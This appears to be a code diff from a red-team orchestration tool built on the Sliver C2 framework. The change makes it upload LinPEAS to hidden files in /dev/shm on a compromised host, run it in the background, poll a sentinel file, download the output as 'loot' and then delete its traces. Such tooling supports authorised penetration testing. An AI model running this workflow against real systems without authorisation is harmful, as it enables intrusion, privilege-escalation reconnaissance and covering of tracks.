@@ -5,9 +5,10 @@ Each public function is a standalone entry point callable from action_runner
 via python_module command type.
 """
 
+import asyncio
 from pathlib import Path
 
-from .base import BaseOperation, save_loot_file, upload_overwrite, execute_long, generate_peas_report
+from .base import BaseOperation, save_loot_file, upload_overwrite, execute_long, extract_download_data, generate_peas_report
 from .armory import get_script_path
 from ..core.database import get_db, execute_write
 
@@ -22,9 +23,10 @@ def _is_checked(val) -> bool:
 async def run_linpeas(op_id: str, session_id: str, params: dict):
     """Upload and execute LinPEAS on the target, capture output, then remove.
 
-    Uses a 20-minute Sliver timeout with an inner ``timeout 1140`` so LinPEAS
-    exits gracefully ~60s before the connection would be killed, preserving
-    any partial output.
+    Runs LinPEAS in the background with output redirected to a file, polls
+    for completion via a sentinel file, then downloads the output.  This
+    avoids the gRPC DEADLINE_EXCEEDED that occurs when LinPEAS runs longer
+    than the Sliver execute timeout.
 
     Parameters:
         filepath: Path to linpeas.sh on the operator machine
@@ -52,6 +54,8 @@ async def run_linpeas(op_id: str, session_id: str, params: dict):
 
     # Upload to a temp location
     remote_path = "/dev/shm/.linpeas.sh"
+    output_path = "/dev/shm/.linpeas.out"
+    done_path = "/dev/shm/.linpeas.done"
 
     op.log_cmd("upload", local_path.name, dest=remote_path)
     try:
@@ -69,58 +73,95 @@ async def run_linpeas(op_id: str, session_id: str, params: dict):
 
     args_str = " ".join(args)
 
-    # Use timeout 1140 inside the shell so LinPEAS exits gracefully
-    # ~60s before the 1200s Sliver timeout would kill the connection.
-    cmd = f'chmod +x {remote_path} && timeout 1140 {remote_path} {args_str}'
-    op.log(f"[*] execute -- /bin/sh -c {cmd}")
+    # Launch LinPEAS in the background: redirect stdout/stderr to a file,
+    # then touch a sentinel when done.  The execute RPC returns immediately
+    # because the shell backgrounds the process.
+    max_duration = 1800  # 30 min hard limit
+    cmd = (
+        f'chmod +x {remote_path} && '
+        f'(timeout -k 10 {max_duration} {remote_path} {args_str} '
+        f'> {output_path} 2>&1; touch {done_path}) &'
+    )
+    op.log(f"[*] execute -- /bin/sh -c {remote_path} {args_str} (background, max {max_duration}s)")
     try:
-        result = await execute_long(session, "/bin/sh", ["-c", cmd], output=True, timeout=1200)
-        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
-        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
-
-        if stdout.strip():
-            local_file = save_loot_file(op.op_id, op.session_id, "linpeas_output.txt", stdout.encode())
-            op.store_loot(
-                "enumeration",
-                "LinPEAS Results",
-                file_path=local_file,
-                description=f"LinPEAS enumeration output ({args_str})",
-                size_bytes=len(stdout),
-            )
-            op.log(f"LinPEAS output collected ({len(stdout)} bytes)")
-            display = stdout[:102400]
-            if len(stdout) > 102400:
-                display += f"\n\n[... truncated, {len(stdout):,} bytes total — see Results for full output]"
-            op.log(display, level="output")
-
-            # Generate HTML report via ParsingPeas
-            db = get_db()
-            row = db.execute(
-                "SELECT id FROM loot WHERE operation_id=? AND name='LinPEAS Results' ORDER BY id DESC LIMIT 1",
-                (op.op_id,),
-            ).fetchone()
-            if row:
-                loot_id = row["id"]
-                output_dir = str(Path(local_file).parent)
-                report_path = generate_peas_report(stdout, output_dir, loot_id)
-                if report_path:
-                    execute_write("UPDATE loot SET report_path=? WHERE id=?", (report_path, loot_id))
-                    op.log("ParsingPeas HTML report generated")
-        else:
-            op.log("LinPEAS produced no stdout output", level="warn")
-
-        if stderr.strip():
-            op.log(f"LinPEAS stderr (truncated): {stderr[:500]}", level="debug")
-
+        await execute_long(session, "/bin/sh", ["-c", cmd], output=False, timeout=30)
     except Exception as e:
-        op.log(f"LinPEAS execution failed: {e}", level="error")
+        op.log(f"Failed to launch LinPEAS: {e}", level="error")
+        return
 
-    # Clean up
+    # Poll for the sentinel file that signals completion
+    poll_interval = 15
+    max_wait = max_duration + 60
+    elapsed = 0
+    op.log("Waiting for LinPEAS to finish...")
+
+    while elapsed < max_wait:
+        await asyncio.sleep(poll_interval)
+        elapsed += poll_interval
+
+        try:
+            result = await execute_long(
+                session, "/bin/sh",
+                ["-c", f'test -f {done_path} && echo DONE || echo RUNNING'],
+                output=True, timeout=15,
+            )
+            status = (result.Stdout or b"").decode().strip()
+            if status == "DONE":
+                break
+        except Exception:
+            # Session hiccup — keep trying
+            pass
+    else:
+        op.log(f"LinPEAS did not finish within {max_wait}s", level="warn")
+
+    # Download the output file
     try:
-        op.log(f"[*] rm -- {remote_path}")
-        await session.rm(remote_path)
-    except Exception:
-        op.log(f"Could not clean up {remote_path}", level="debug")
+        op.log(f"[*] download -- {output_path}")
+        dl = await session.download(output_path)
+        raw = extract_download_data(dl)
+        stdout = raw.decode("utf-8", errors="replace") if raw else ""
+    except Exception as e:
+        op.log(f"Failed to download LinPEAS output: {e}", level="error")
+        stdout = ""
+
+    if stdout.strip():
+        local_file = save_loot_file(op.op_id, op.session_id, "linpeas_output.txt", stdout.encode())
+        op.store_loot(
+            "enumeration",
+            "LinPEAS Results",
+            file_path=local_file,
+            description=f"LinPEAS enumeration output ({args_str})",
+            size_bytes=len(stdout),
+        )
+        op.log(f"LinPEAS output collected ({len(stdout)} bytes)")
+        display = stdout[:102400]
+        if len(stdout) > 102400:
+            display += f"\n\n[... truncated, {len(stdout):,} bytes total — see Results for full output]"
+        op.log(display, level="output")
+
+        # Generate HTML report via ParsingPeas
+        db = get_db()
+        row = db.execute(
+            "SELECT id FROM loot WHERE operation_id=? AND name='LinPEAS Results' ORDER BY id DESC LIMIT 1",
+            (op.op_id,),
+        ).fetchone()
+        if row:
+            loot_id = row["id"]
+            output_dir = str(Path(local_file).parent)
+            report_path = generate_peas_report(stdout, output_dir, loot_id)
+            if report_path:
+                execute_write("UPDATE loot SET report_path=? WHERE id=?", (report_path, loot_id))
+                op.log("ParsingPeas HTML report generated")
+    else:
+        op.log("LinPEAS produced no output", level="warn")
+
+    # Clean up all temp files
+    for path in (remote_path, output_path, done_path):
+        try:
+            await session.rm(path)
+        except Exception:
+            pass
+    op.log(f"[*] rm -- {remote_path} {output_path} {done_path}")
 
 
 async def run_pspy(op_id: str, session_id: str, params: dict):
